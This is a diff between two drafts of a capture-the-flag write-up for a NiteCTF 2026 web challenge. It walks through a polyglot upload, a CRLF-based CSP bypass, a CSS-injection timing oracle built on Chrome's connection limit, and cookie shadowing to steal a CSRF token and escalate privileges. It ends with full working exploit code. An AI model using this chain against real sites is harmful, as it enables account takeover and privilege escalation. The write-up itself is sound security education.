@@ -1,4 +1,4 @@
-This challenge is from NiteCTF 2026, authored by @wixter_07. I always appreciate CTFs that run a writeup competition alongside the main event, because you simply can't slop a writeup lol
+This challenge is from NiteCTF 2026, authored by @wixter_07. This one was really interesting, especially the part of the chain that abuses Chrome's 6-connections-per-origin behaviour. I had run into that behaviour before, but only as a bug, not as something I ever thought could be turned into an oracle. A nice lesson in how a browser quirk you normally treat as a nuisance can become an oracle.
 
 `Disclaimer`: English isn't my first language, so forgive me for any grammatical errors 😭
 
@@ -6,20 +6,24 @@ This challenge is from NiteCTF 2026, authored by @wixter_07. I always appreciate
   <video src="https://media.tenor.com/GkkSj_sMGQcAAAPo/alexswrld-alexswrid.mp4" width="200" autoplay loop muted playsinline></video>
 </div>
 
+TL;DR
+
+We can upload a malicious file that contains a JS script, bypass the CSP via CRLF in the filename, then use CSS injection with Chrome's 6-connection pool as an oracle, together with cookie shadowing, to leak the admin's CSRF token, promote our account to `agent`, and read `/staff/vault`.
+
 Let's do a quick overview first of what the web app does, what features it has, and which ones look interesting.
-### Dashboard
+## Dashboard
 
 ![[Pasted image 20261214135854.png]]
 
-### New Ticket Form
+## New Ticket Form
 
 ![[Pasted image 20261214135938.png]]
 
-### Ticket page
+## Ticket page
 
 ![[Pasted image 20261214140035.png]]
 
-### Settings 
+## Settings 
 
 ![[Pasted image 20261214141943.png]]
 
@@ -29,23 +33,24 @@ from what u can see It's a pretty small app: the dashboard is really just a list
   <img src="monkey_sniff.gif" width="250">
 </div>
 
-Two things felt very sus: the Escalate section on the ticket page, and the Bearer token in Settings. Let's dig into Escalate, because just from the name "escalate" it's already very interesting
-### Escalate
+Two things felt very sus: the Escalate section on the ticket page, and the Bearer token in Settings. Let's dig into Escalate first, and just take note of the Bearer token for now, since we cannot see yet where it gets used.
+
+## Escalate
 
 ![[Pasted image 20261214193550.png]]
 
 ![[Pasted image 20261214151155.png]]
 
-Okay, so what the `POST /escalate` route does is pretty simple. It triggers the bot visit, and we can already guess that this URL is where the bot goes. Classic bot-challenge setup.
+Okay, so what `POST /escalate` does is pretty simple. It triggers the bot visit, and we can already guess that the URL we put in the body is where the bot goes. Classic bot-challenge setup
 
 And one more thing: the hostname has to be exactly `helpdesk.tessera.test` or `files.tessera.test`, so we can't send the bot to our own server.
 
-Okay, so what can we do now? Take a look at the message you get when a URL gets rejected: _"Only links to Tessera tickets or attachments can be escalated."_ Which made me ask: wait, can we upload any file?
+Okay, so what can we do now? Take a look at the message you get when a URL gets rejected: _"Only links to Tessera tickets or attachments can be escalated."_ So from this we can assume: we can upload an attachment, point the bot at that attachment, and use it for the escalation. And if that really works, it brings up the question: can we upload any file?
 ### Post tickets
 
 ![[Pasted image 20261214195151.png]]
 
-From the `POST /tickets` route there's a message: _"Attachments must be PNG, JPEG, GIF or WebP screenshots."_ The check runs through `sniffImage()`. I'm curious how that function verifies it, so let me dig in
+From the `POST /tickets` route there's a message: _"Attachments must be PNG, JPEG, GIF or WebP screenshots."_ The check runs through `sniffImage()`. If our earlier thesis is right, that we escalate through an attachment, then there has to be a way to bypass this check. So let me dig into `sniffImage()`
 ### sniffImage
 
 ![[Pasted image 20261214195222.png]]
@@ -55,7 +60,7 @@ From the `POST /tickets` route there's a message: _"Attachments must be PNG, JPE
 - `buf.subarray(0, 6).toString('latin1') === 'GIF89a'` or `'GIF87a'`. It is basically the `GIF` identifier, and the bytes after it are just the version (89a for 1989, 87a for 1987). The version does not matter here.
 - `buf.subarray(0, 4).toString('latin1') === 'RIFF'` and `buf.subarray(8, 12).toString('latin1') === 'WEBP'`. Same as the ones above, this is the WEBP identifier
 
-Okay, here is what makes `sniffImage` interesting. Like I broke down above, it only checks the identifier. It never parses the whole file.
+Okay, so our earlier thesis was right: `sniffImage` can be bypassed, because it only checks the identifier. Like I broke down above, it never parses the whole file.
 
 > [!question]- Why is an identifier-only check dangerous?
 >Let's understand briefly what the identifier is for. A simple example is an image viewer, Photoshop or whatever. To show a picture, the viewer needs pixels, but a file like PNG, JPEG, GIF, WebP and so on is not pixels, it is bytes. So it has to be decoded into pixels, and each format lays out those bytes differently, which means the decoding step is different for each one.
@@ -72,11 +77,11 @@ Okay, here is what makes `sniffImage` interesting. Like I broke down above, it o
 >
 >![[Pasted image 20261214220130.png]]
 >
->Both files have the same content: a script that changes document.title.
+>You can see both files have the same content: a script that changes document.title. 
 >
->When we open poc.gif we get Content-Type: image/gif, the browser treats it as a gif, so our JS script does not run. When we open poc.html our JS script runs right away, because it is treated as HTML, and our JS script runs in HTML.
+>When we open poc.gif, we get Content-Type: image/gif and the browser treats it as a gif, so our JS script does not run. When we open poc.html, our JS script runs right away because it is treated as HTML.
 
-So at this point I just try a simple script with the `GIF89a` identifier. It does not have to be GIF, PNG or JPEG would pass the check the same way, but GIF is the easiest to write by hand since the identifier is plain ASCII.
+Let's do a quick PoC: upload an HTML file with a JS script in it, and bypass `sniffImage` with the `GIF89a` identifier.
 
 ``` bash
 printf 'GIF89a<script>document.title="pwned"</script>' > poc.html
@@ -89,21 +94,20 @@ printf 'GIF89a<script>document.title="pwned"</script>' > poc.html
 
 Then I got blocked. And this CSP is different from the one in `server.js`. Outside of that, there's no other app file that sets a CSP header. So the only thing I can think of is that it must be the proxy setting that CSP. Let's check our proxy configuration
 
-### Tessera.conf
-
-![[Pasted image 20261215054853.png]]
-
-Okay, so the CSP that blocked us really did come from the proxy. And the way it is written makes it very bypassable.
-
-Before we go further, let's recall how that path is built on the upload side
+Before we go further, let's understand how that path is built on the upload side
 
 ![[Pasted image 20261215060123.png]]
 
-`fid` is 32 hex, which is exactly what `[a-f0-9]{32}` expects. The second segment is just the original filename, percent-encoded. And that second segment is what the regex captures as `$fname`
+![[Pasted image 20261216130639.png]]
 
-What makes this bypassable is exactly that: `$fname` is placed straight into the header value. An HTTP response is headers followed by a body. Headers are just lines ending in `\r\n`, and the header block ends with one extra empty line, so the boundary between headers and body is `\r\n\r\n` (basically CRLF injection).
+So the URL is `FILES` + `fid` + filename, and `FILES` is `http://files.tessera.test`. If our earlier guess is right, that a proxy is the one setting the CSP header, then the proxy that handles `files.tessera.test` is the one we need to look at.
+### Tessera.conf
 
-Because the `fname` value goes straight into the `Content-Disposition` header, if we make our filename contain `\r\n\r\n`, everything below it becomes body, since, as mentioned earlier, `\r\n\r\n` is the separator between headers and body. And because the CSP header sits below `Content-Disposition`, it goes into the body too. CSP only works as a header, so once it is in the body, it is no longer active, and the sandbox is gone.
+![[Pasted image 20261216131310.png]]
+
+Okay, so the CSP that blocked us really did come from the proxy. And the way it is written makes it very bypassable.
+
+What makes this bypassable is exactly that: `$fname` goes straight into the header value. An HTTP response is headers followed by a body, headers are lines ending in `\r\n`, and an empty line (`\r\n\r\n`) is the separator between headers and body. If our filename contains `\r\n\r\n`, everything below it becomes body. Since the CSP header sits below `Content-Disposition`, it becomes part of the body when we inject from `Content-Disposition`, not a header anymore. CSP only works as a header, so once it is in the body it is inactive, and the sandbox is gone.
 
 ![[Pasted image 20261215083205.png]]
 
@@ -121,29 +125,29 @@ So we can conclude that the filename does not matter at all for deciding which f
 
 And how does nginx recognise the extension? Same reason as the Python server: it has a table of what `.html`, `.png` and so on map to, returns the matching `Content-Type`, and the browser follows that header to treat the file as that type.
 
-![[Pasted image 20261215092751.png]]
-
 Let's do a PoC. We upload a file named `poc.gif` with this content:
 
 ``` bash
 printf 'GIF89a<script>document.title="pwned"</script>' > poc.gif
 ```
 
+![[Pasted image 20261215092751.png]]
+
 ![[Pasted image 20261215094137.png]]
 
-From the `poc.gif` we uploaded, this is the starting state: opening it directly treats it as a gif
+Opening the `poc.gif` we uploaded directly, the browser treats it as a GIF
 
 ![[Pasted image 20261215094041.png]]
 
-Proof that the filename and extension can be anything we want: as long as the `fid` is the same, it refers to the same file, and the extension decides what it's treated as.
+The screenshot above proves the filename can be anything: as long as the `fid` is the same, it is the same file, and the extension decides how the browser treats it.
 
 ![[Pasted image 20261215094723.png]]
 
-Now, when we put a CRLF in the filename, the console error is gone. That means the CSP is bypassed. But the script still doesn't execute.
+Okay, now let's do our CRLF. With the CRLF in the filename, the console error is gone, which means the CSP is bypassed. But the script still does not execute
 
 ![[Pasted image 20261215095545.png]]
 
-So what happens? The answer is in the HTTP response. The CSP is now in the body, but `Content-Length` is still 45, which is the file size. `Content-Length` tells the browser how many bytes of body to read, and since the headers are now part of the body, our script sits below them and never gets read. The first 45 bytes are all filled with header text now.
+So what happens? The answer is in the HTTP response. The CSP is now in the body, but `Content-Length` is still 45, which is the file size. `Content-Length` tells the browser how many bytes of body to read. The headers that leaked into the body use up that quota, so our script, which used to sit right at the start of the body, gets pushed down past it and never gets read
 
 What trick can we use? It is pretty simple: pad the malicious file with junk. The file size gets bigger, so `Content-Length` increases too. We put the junk after the script, so even though the browser still can't read the whole file, because the headers are now part of the body, that's fine. We only need it to read as far as the end of our script. The junk is only there to increase `Content-Length`, it isn't meant to be read.
 
@@ -175,16 +179,15 @@ Okay, our initial guess was right: there is a route that escalates the role, and
 
 ![[Pasted image 20261215115401.png]]
 
-
 So all we have to do is make the bot send the POST to `/staff/members` with our username, and our role becomes `agent`.
 
-But there is one problem. Looking at the code above, there is a CSRF check on every POST request, so we have to find a way to leak the token.
+But there is one problem. Looking at the code above, there is a CSRF check on every POST request, so we have to find a way to leak the CSRF token.
 
 ![[Pasted image 20261215115721.png]]
 
 And luckily, the CSRF token is only generated once per session, which makes it easier for us to leak compared to a new token on every request.
 
-### CSS Injection 
+## CSS Injection 
 
 After spending some time thinking about how to leak the CSRF token, I looked around the app and noticed the CSRF token lives in an attribute
 
@@ -202,7 +205,7 @@ So because of that, CSS injection is worth a try, and I'm looking for where we c
 
 Looking at the `GET /theme.css` route, it serves CSS, and we can put our own custom CSS in, because it pulls the theme from `themeOf(res.locals.user)`, which reads `u.theme` (the user's own theme) and only falls back to `DEFAULT_THEME` if it is not set.
 
-And one more thing to look at: that theme gets sent as the response through `views.themeCss`. Let's see what that does.
+And one more thing to look at: that theme gets sent as the response through `views.themeCss`. Let's see where our values end up in the CSS template.
 
 ![[Pasted image 20261215200920.png]]
 
@@ -246,6 +249,9 @@ Okay, so this is where our custom CSS lands. The interesting part: if we could i
 > ```css
 > .topbar { background-color: red; } :root:has(meta[name="csrf-token"][content^="60"]) .topbar { ... } :root:has(meta[name="csrf-token"][content^="61"]) .topbar { ... }
 > ```
+> 
+> With many rules in one value, we could ask several guesses at once in a single round, instead of one yes/no question per round.
+> 
 
 ![[Pasted image 20261215192248.png]]
 
@@ -260,6 +266,7 @@ Now the important part of CSS injection is the oracle: how do we know whether th
 ![[Pasted image 20261215221308.png]]
 
 ![[Pasted image 20261215222814.png]]
+source: [client_socket_pool_manager.cc](https://chromium.googlesource.com/chromium/src/+/master/net/socket/client_socket_pool_manager.cc)
 
 Found the oracle. First we need to know one Chrome behaviour: it only opens up to 6 connections to the same origin at once.
 
@@ -271,54 +278,51 @@ Which is why `/api/live/poll` fits: we can set a `timeout`, and the request stay
 
 So for our oracle, on a true guess we fire a lot of requests, they use up all six slots and the rest have to wait, so the request takes long. On a false guess, nothing is filling the slots, so it finishes fast.
 
-### Monitoring the oracle
+## Monitoring the oracle
 
-So we already have the oracle: on a true guess we fire a bunch of requests to hit the Chrome behaviour so the response takes long, on a false guess it comes back fast.
-
-We can use the same trick to monitor each round of the CSS injection. Suppose we guess the token starts with `8`: once the CSS is loaded, our XSS fires a request. Before firing it, we note the time with `performance.now()`, which is milliseconds since this page started loading. When the request finishes, we subtract the two.
+Okay, so we can make a true guess slower than a false one. But how do we actually know whether the rule we put in is true or false?  
+  
+Say our current state is: the CSS is loaded, and we are probing one guess. If the rule is true, a request to the same origin as the CSS gets slow, otherwise, it comes back fast. So to monitor it, we can just send a fetch from the XSS to that same origin. Before the fetch we note t0, and when it finishes we take the difference dt.
 
 ``` js  
 const t0 = performance.now();  
 await fetch('http://helpdesk.tessera.test/static/style.css ', { mode: 'no-cors' });  
 const dt = performance.now() - t0;
 
-const match = dt > L;
+const match = dt > trueThreshold;
 ```
 
-> [!note]- What `L` is
-> After subtracting the two `performance.now()` values we have `dt`, but we still need to know how big `dt` has to be to count as a match.
->
-> That is what `L` is for. Before exploiting, we calibrate first with one case we already know is true and one we know is false.
->
-> True case, `content^=""` is always true because every string starts with the empty string:
->
-> ```css
-> red; :root:has(meta[name="csrf-token"][content^=""]) & { background-image: url(/api/live/poll?timeout=300&h=0), url(/api/live/poll?timeout=300&h=1), ... }
-> ```
->
-> False case, `content^=" "` is always false because the token is hex, so it never starts with a space:
->
-> ```css
-> red; :root:has(meta[name="csrf-token"][content^=" "]) & { background-image: url(/api/live/poll?timeout=300&h=0), url(/api/live/poll?timeout=300&h=1), ... }
-> ```
->
-> Measuring both gives us roughly what a true and a false look like:
->
-> ```
-> whenFalse ≈ 4ms
-> whenTrue  ≈ 325ms
-> L = (whenFalse + whenTrue) / 2
-> ```
->
-> We do not need the full `whenTrue` to count as a match, since latency varies anyway. The midpoint is enough because the false case never gets near it, and it also covers the case where `whenTrue` comes back faster than it did during calibration.
+`performance.now()` is milliseconds since this page started loading. You can just treat it as marking the time, like a stopwatch.
 
 > [!note]- Why `fetch('/static/style.css')`
 > We do not have to hit `/static/style.css` in particular. All we need is a request to the same origin as the oracle, so it ends up in the same connection pool. If the guess is false our fetch comes back fast, if the guess is true it comes back slow, and that is what we measure.
->
-> ```js
-> await fetch('http://helpdesk.tessera.test/static/style.css', { mode: 'no-cors' });
-> ```
-### Updating our CSS
+
+## Calibration
+
+After subtracting the two `performance.now()` values we have `dt`, but we still need to know how big `dt` has to be to count as a match.
+
+That is what `trueThreshold` is for. Before exploiting, we calibrate first with one case we already know is true and one we know is false.
+
+True case, we just match the `meta` tag itself. Every logged-in page has a `csrf-token` meta tag, so this always matches:
+
+``` css  
+red; :root:has(meta[name="csrf-token"]) & { background-image: url(/api/live/poll?timeout=300&h=0), url(/api/live/poll?timeout=300&h=1), ... }
+```
+
+False case, `content^=" "` is always false because the token is hex, so it never starts with a space:
+
+``` css  
+red; :root:has(meta[name="csrf-token"][content^=" "]) & { background-image: url(/api/live/poll?timeout=300&h=0), url(/api/live/poll?timeout=300&h=1), ... }
+```
+
+Measuring both gives us roughly what a true and a false look like:
+
+whenFalse ≈ 4ms  
+whenTrue ≈ 325ms  
+L = (whenFalse + whenTrue) / 2
+
+We do not need the full `whenTrue` to count as a match, since latency varies anyway. The midpoint is enough because the false case never gets near it, and it also covers the case where `whenTrue` comes back faster than it did during calibration.
+## Updating our CSS
 
 ![[Pasted image 20261216053327.png]]
 
@@ -326,19 +330,18 @@ const match = dt > L;
 
 ![[Pasted image 20261216054133.png]]
 
-So after we have the oracle, to monitor it we need a way to update our CSS ruleset each round. We cannot ask the bot to POST the theme, because of course that needs a CSRF token. Luckily the author gave us a place to update it: `PUT /api/v1/theme`, which takes an API token and writes the theme for the user that token belongs to. And we already have that from the start, since `/settings` gives us an API token.
+So after we have the oracle, to monitor it we need a way to update our CSS ruleset each round. We cannot ask the bot to POST the theme: `POST /settings/theme` needs a CSRF token, and even with it the admin is rejected with 403, because staff accounts use the default theme. Luckily the author gave us a place to update it: `PUT /api/v1/theme`, which takes an API token and writes the theme for the user that token belongs to. And we already have that from the start, since `/settings` gives us an API token.
 
-That route also solves the cross-origin problem: the XSS page is on`:8081`, and the app on`:80`, and `/api/v1` is the only router that runs `api.use(cors())`. That means it sets `Access-Control-Allow-Origin: *`. So the bot can use our own token to update our theme.
+That route also solves the cross-origin problem: the XSS page is on `:8081` and the app is on `:80`, so a request from our page to the app is cross-origin. But `/api/v1` runs `api.use(cors());`, which sets `Access-Control-Allow-Origin: *`, so the bot can use our own token to update our theme.
+## Search Optimization 
 
-### Search Optimization 
-
-Remember that we can only post one rule per theme value, because we cannot escape with `}`. The CSRF token is 32 hex characters, and asking about one character at a time would be 16 guesses per character, over 500 requests, which would never fit in the bot's window. 
+Remember that we can only post one rule per theme value, because we cannot escape with `}`. The CSRF token is 32 hex characters, and asking about one character at a time would be 16 guesses per character, over 500 requests, which would never fit in the bot's window (Review_ms). 
 
 ![[Pasted image 20261216060524.png]]
 
 So we use binary search. If you don't know binary search, learn it now, it is very useful for this kind of optimisation: [Binary Search - GeeksforGeeks](https://www.geeksforgeeks.org/dsa/binary-search/ "https://www.geeksforgeeks.org/dsa/binary-search/").
 
-Let's take the first character. It is one of 16 hex values, so we split them in half and ask about one half. We can do that inside a single `:has(...)` by listing all the candidates:
+Let's take the first character. It is one of 16 hex values, so we split them in half and ask about one half.
 
 ``` css  
 :root:has(  
@@ -382,157 +385,199 @@ And so on for the rest of the token. 4 × 32 = 128 requests
 
 Note that this only works because our oracle gives us a boolean, true or false.
 
-### Shadowing `/theme.css` with our own session
+## Shadowing `/theme.css` with our own session
 
 ![[Pasted image 20261216063405.png]]
 
 ![[Pasted image 20261216063514.png]]
 
-Now the last problem: the admin cannot post their own theme, so we have to post it with our own account. But how does the admin load our CSS, when `GET /theme.css` renders `themeOf(res.locals.user)` and `res.locals.user` is just whoever the session belongs to?
+You might be wondering: how do we actually get the bot to load our CSS? The admin cannot set a theme of their own, so it has to be us who post it, and the admin's page still has to load it. But `GET /theme.css` renders `themeOf(res.locals.user)`, and `res.locals.user` is just whoever the session belongs to.
 
-The trick is cookie shadowing. We only need our session for the `/theme.css` request itself; everything else has to stay on the admin's session, because the CSRF token and `POST /staff/members` come from it. So we set our cookie on that exact path only:
+The trick is cookie shadowing. We only need our session when requesting `/theme.css` so it loads our CSS. For everything else, like the CSRF token and `POST /staff/members`, we still need the admin session. And from the XSS we can do exactly that: set our cookie for the `/theme.css` path only.
 
 ``` js  
 document.cookie = 'tessera_sid=<our sid>; path=/theme.css';
 ```
 
-### Putting it all together - Exploit
+## Putting it all together - Exploit
 
+### 1. Upload our malicious file
 
+![[Pasted image 20261216160804.png]]
 
+### 2. Triggering the bot
 
-#### Palod.html
+![[Pasted image 20261216160518.png]]
+
+Why does it suddenly use `helpdesk.tessera.test:8081`, why not just `files.tessera.test`? We know our XSS runs on the file storage, which is on port 8081, and that `server_name` is `files.tessera.test`.
+
+But if we run `document.cookie` for the shadow there, the cookie is set for `files.tessera.test` and will not be sent when the bot opens the app on `helpdesk.tessera.test`, because the host is different.
+
+### 3. Check role
+
+![[Pasted image 20261216160849.png]]
+
+To know or monitor whether the escalation has finished or not, we can use `GET /api/v1/me`. It also shows whether our exploit failed or not. Once the role is `agent`, we can just query the flag from `/staff/vault`.
+## FLAGG 
+
+![[Pasted image 20261216160631.png]]
+
+### Final palod
 
 ``` html
 GIF89a
-<script>
-(async () => {
-  const app = 'http://helpdesk.tessera.test';
-  const sid = 'PASTE_SID', apiToken = 'PASTE_TOKEN', username = 'PASTE_USERNAME';
-  const sleep = ms => new Promise(r => setTimeout(r, ms));
-  const hex = '0123456789abcdef';
-  const pollTimeout = 300, reopenAfter = 2500, budget = 72000;
-  let threshold, minWait;   // set by calibration
-  const start = Date.now();
+<script type="module">
+const app = 'http://helpdesk.tessera.test';
+const sid = 's%3ABYOQpZLo70TlYUMf1Erd9oiGnte7dtpb.LI4gdab6sBpRNN5y0KdwIu9hwDZvdcP5Tgs6qZRB7vA';
+const apiToken = 'tsk_7d14d408eb7698064c4f06f44e313bd5f9ad39d2';
+const username = 'mister_bean';
 
-  // cookies ignore ports: this shadows the admin session for /theme.css only
-  document.cookie = 'tessera_sid=' + sid + '; path=/theme.css';
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const hex = '0123456789abcdef';
+const pollTimeout = 300, reopenAfter = 2500, budget = 72000;
+const start = Date.now();
 
-  let progress = 'boot', pollSeq = 0, seq = 0, popup, popupBorn;
+let threshold, minWait;
+let progress = 'boot';
+let pollSeq = 0, seq = 0, popup, popupBorn;
 
-  // primary is the question, accent is the progress we report
-  const setTheme = primary => fetch(`${app}/api/v1/theme`, {
+// cookie shadowing
+document.cookie = 'tessera_sid=' + sid + '; path=/theme.css';
+
+async function setTheme(primary) {
+  await fetch(app + '/api/v1/theme', {
     method: 'PUT',
     headers: { 'content-type': 'application/json', authorization: 'Bearer ' + apiToken },
     body: JSON.stringify({ primary, accent: progress }),
   });
+}
 
-  // nine polls behind a :has() condition
-  const rule = sel => {
-    const n = ++pollSeq;
-    const polls = Array.from({ length: 9 },
-      (_, i) => `url(/api/live/poll?timeout=${pollTimeout}&h=${i}&n=${n})`);
-    return `red; :root:has(${sel}) & { background-image: ${polls.join(',')}`;
-  };
-  const metas = ps => ps.map(p => `meta[name="csrf-token"][content^="${p}"]`).join(',');
+function rule(selector) {
+  const n = ++pollSeq;
+  const polls = [];
+  for (let i = 0; i < 9; i++) polls.push(`url(/api/live/poll?timeout=${pollTimeout}&h=${i}&n=${n})`);
+  return `red; :root:has(${selector}) & { background-image: ${polls.join(',')}`;
+}
 
-  // time one request to the app origin
-  const probe = async () => {
-    const t0 = performance.now();
-    try { await fetch(`${app}/static/style.css?p=${Math.random()}`, { credentials: 'include', mode: 'no-cors' }); } catch (e) {}
-    return performance.now() - t0;
-  };
+function metas(prefixes) {
+  return prefixes.map(p => `meta[name="csrf-token"][content^="${p}"]`).join(',');
+}
 
-  // the bot closes popups after 3s
-  const openPage = async () => {
-    const url = `${app}/n?r=${++seq}`;
-    if (popup && !popup.closed && performance.now() - popupBorn <= reopenAfter) {
-      popup.location = url;
-      await sleep(25);
-    } else {
-      try { if (popup && !popup.closed) popup.close(); } catch (e) {}
-      popup = window.open(url, 'pw' + seq);
-      popupBorn = performance.now();
-      await sleep(40);
-    }
-  };
+async function probe() {
+  const t0 = performance.now();
+  try {
+    await fetch(`${app}/static/style.css?p=${Math.random()}`, { credentials: 'include', mode: 'no-cors' });
+  } catch (e) {}
+  return performance.now() - t0;
+}
 
-  const median = a => a.slice().sort((x, y) => x - y)[a.length >> 1];
-
-  // wait until a probe is slow; returns how long it took, or null on timeout
-  // false is detected early after minPolls probes and minWaitMs
-  const waitForSlow = async (maxWait, minPolls = Infinity, minWaitMs = Infinity) => {
-    const t0 = performance.now();
-    let n = 0;
-    while (performance.now() - t0 < maxWait) {
-      if (await probe() >= threshold) return performance.now() - t0;
-      if (++n >= minPolls && performance.now() - t0 >= minWaitMs) return null;
-    }
-    return null;
-  };
-
-  // is this selector true? a slow probe means yes
-  const ask = async sel => {
-    await setTheme(rule(sel));
-    await openPage();
-    return await waitForSlow(1600, 4, minWait) !== null;
-  };
-
-  popup = window.open(`${app}/n?r=0`, 'pw0');
+async function openPage() {
+  const url = `${app}/n?r=${++seq}`;
+  if (popup && !popup.closed && performance.now() - popupBorn <= reopenAfter) {
+    popup.location = url;
+    await sleep(25);
+    return;
+  }
+  try { if (popup && !popup.closed) popup.close(); } catch (e) {}
+  popup = window.open(url, 'pw' + seq);
   popupBorn = performance.now();
-  await sleep(400);
+  await sleep(40);
+}
 
-  // calibration false: a prefix that can never match, the pool stays empty
-  await setTheme(rule(metas([' '])));
+async function waitForSlow(maxWait, minProbes = Infinity, minWaitMs = Infinity) {
+  const t0 = performance.now();
+  let n = 0;
+  while (performance.now() - t0 < maxWait) {
+    if (await probe() >= threshold) return performance.now() - t0;
+    if (++n >= minProbes && performance.now() - t0 >= minWaitMs) return null;
+  }
+  return null;
+}
+
+// is this selector true? a slow probe means yes
+async function ask(selector) {
+  await setTheme(rule(selector));
   await openPage();
-  const idles = [];
-  for (let i = 0; i < 6; i++) idles.push(await probe());
-  const idle = median(idles);
-  threshold = Math.min(240, Math.max(140, Math.round(idle * 1.8)));
+  return (await waitForSlow(1600, 4, minWait)) !== null;
+}
 
-  // calibration true: the empty prefix matches every token, the pool fills up
-  const trueSamples = [];
-  for (let i = 0; i < 3; i++) {
-    await setTheme(rule(metas([''])));
-    await openPage();
-    trueSamples.push(await waitForSlow(1800));
-    await setTheme('red');
-    await openPage();
-    await sleep(pollTimeout + 120);
-  }
-  const okTrue = trueSamples.filter(v => v !== null);
-  const calFailed = okTrue.length < 2;
-  const trueMedian = okTrue.length ? median(okTrue) : 0;
-  minWait = Math.min(600, Math.max(360, Math.round(Math.max(0, ...okTrue) + 100)));
-  progress = (calFailed ? 'cal failed: ' : '') +
-    `cal idle=${Math.round(idle)} true=${Math.round(trueMedian)} threshold=${threshold} wait=${minWait}`;
+function median(list) {
+  const sorted = list.slice().sort((a, b) => a - b);
+  return sorted[sorted.length >> 1];
+}
+
+popup = window.open(`${app}/n?r=0`, 'pw0');
+popupBorn = performance.now();
+await sleep(400);
+
+// calibration false: a prefix that can never match , because a CSRF token is in hex format, it never contains spaces
+await setTheme(rule(metas([' '])));
+await openPage();
+
+const idles = [];
+for (let i = 0; i < 6; i++) idles.push(await probe());
+const idle = median(idles);
+threshold = Math.min(240, Math.max(140, Math.round(idle * 1.8)));
+
+// calibration true: match the meta tag itself, it is on every logged-in page
+const trueSamples = [];
+for (let i = 0; i < 3; i++) {
+  await setTheme(rule('meta[name="csrf-token"]'));
+  await openPage();
+  trueSamples.push(await waitForSlow(1800));
   await setTheme('red');
-  if (calFailed) return;
+  await openPage();
+  await sleep(pollTimeout + 120);
+}
 
-  // binary search the admin csrf token: 32 chars, 4 rounds each
-  let csrf = '';
-  while (csrf.length < 32 && Date.now() - start < budget) {
-    let lo = 0;
-    for (let bit = 3; bit >= 0; bit--) {
-      const half = 1 << bit;
-      const prefixes = Array.from({ length: half }, (_, k) => csrf + hex[lo + k]);
-      if (!await ask(metas(prefixes))) lo += half;   // false: other half
-    }
-    csrf += hex[lo];
-    progress = `token=${csrf}`;
+const ok = trueSamples.filter(v => v !== null);
+const calFailed = ok.length < 2;
+const trueMedian = ok.length ? median(ok) : 0;
+minWait = Math.min(600, Math.max(360, Math.round(Math.max(0, ...ok) + 100)));
+
+progress = (calFailed ? 'cal failed: ' : '') +
+  `cal idle=${Math.round(idle)} true=${Math.round(trueMedian)} threshold=${threshold} wait=${minWait}`;
+await setTheme('red');
+if (calFailed) throw new Error('calibration failed');
+
+// binary search the admin csrf token: 32 chars, 4 rounds each
+let csrf = '';
+while (csrf.length < 32 && Date.now() - start < budget) {
+  let lo = 0;
+  for (let bit = 3; bit >= 0; bit--) {
+    const half = 1 << bit;
+    const prefixes = [];
+    for (let k = 0; k < half; k++) prefixes.push(csrf + hex[lo + k]);
+    if (!await ask(metas(prefixes))) lo += half;
   }
+  csrf += hex[lo];
+  progress = `token=${csrf}`;
+}
 
-  // promote ourselves to agent
-  if (csrf.length === 32) await fetch(`${app}/staff/members`, {
-    method: 'POST', credentials: 'include', mode: 'no-cors',
+// promote ourselves to agent
+if (csrf.length === 32) {
+  await fetch(app + '/staff/members', {
+    method: 'POST',
+    credentials: 'include',
+    mode: 'no-cors',
     headers: { 'content-type': 'application/x-www-form-urlencoded' },
     body: `username=${encodeURIComponent(username)}&role=agent&_csrf=${csrf}`,
   }).catch(() => {});
+}
 
-  progress = csrf.length === 32 ? `done:${csrf}` : `timeout:${csrf}`;
-  await setTheme('red');
-})();
+progress = csrf.length === 32 ? `done:${csrf}` : `timeout:${csrf}`;
+await setTheme('red');
 </script>
 <!-- padding, only to increase Content-Length so the leaked header text does not eat the script -->
 <!--PPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPPP